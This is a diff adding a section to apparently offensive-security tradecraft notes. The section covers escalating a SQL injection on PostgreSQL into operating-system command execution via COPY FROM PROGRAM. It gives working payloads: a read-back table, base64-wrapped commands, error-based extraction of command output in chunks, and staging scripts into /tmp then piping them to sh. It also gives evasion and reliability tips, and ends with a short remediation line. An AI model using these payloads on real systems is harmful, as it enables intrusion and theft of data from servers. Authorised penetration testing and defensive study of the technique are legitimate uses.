@@ -970,3 +970,33 @@ database` until `rdns = false` and `dns_canonicalize_hostname = false` are set i
 skewed. asyncssh's `start_sftp_client()` gives file transfer over the same
 session. Validate the password first with `impacket-getTGT` — the ccache both
 proves the credential and feeds every other `-k` tool.
+
+## PostgreSQL: COPY FROM PROGRAM as an egress-free RCE + read-back channel
+
+When SQLi (or any SQL foothold) lands on PostgreSQL, OS command execution does
+not require superuser — it requires the `pg_execute_server_program` role.
+Enumerate it before assuming "just a DB":
+`SELECT pg_has_role(current_user,'pg_execute_server_program','MEMBER')`. If true,
+`COPY <t> FROM PROGRAM '<cmd>'` runs `<cmd>` as the server's OS user (`postgres`).
+
+Read output back **without any outbound connection** — ideal when egress is
+blocked/unknown and for blind-but-error-reflecting injections:
+- `CREATE TABLE pwn(o text); COPY pwn FROM PROGRAM '(<cmd>) 2>&1 | base64 -w0';`
+- then exfil via an error-based oracle: cast the stored output to a type it
+  can't be, so the value lands in the DB error message the app reflects, e.g.
+  `... || CAST((SELECT substr(string_agg(o,''),N,CHUNK) FROM pwn) AS int) || ...`
+  → `invalid input syntax for integer: "<chunk>"`. Loop `N` over chunks.
+
+Practical notes that save a run:
+- If the injection sits in a length-capped field, each *command* is small; stage
+  long scripts on-target in chunks (`COPY (SELECT '') TO PROGRAM 'printf %s
+  <b64chunk> >> /tmp/.q'`) then `base64 -d /tmp/.q | sh`.
+- base64-wrap every command (`echo <b64> | base64 -d | sh`) so shell
+  metacharacters never traverse the HTTP→JSON→app→SQL→`sh -c` layers.
+- **Never** `DROP`/alter your read-back table from a nested `psql` *inside* the
+  same injected `COPY` — the outer COPY holds a lock the inner statement waits
+  on, deadlocking and stranding backends. Drop it as a standalone injection when
+  no COPY-into-it is in flight; recover stuck sessions with
+  `pg_terminate_backend`.
+Fix to cite: revoke `pg_execute_server_program`/`pg_*_server_files` from app
+roles and parameterise all queries.
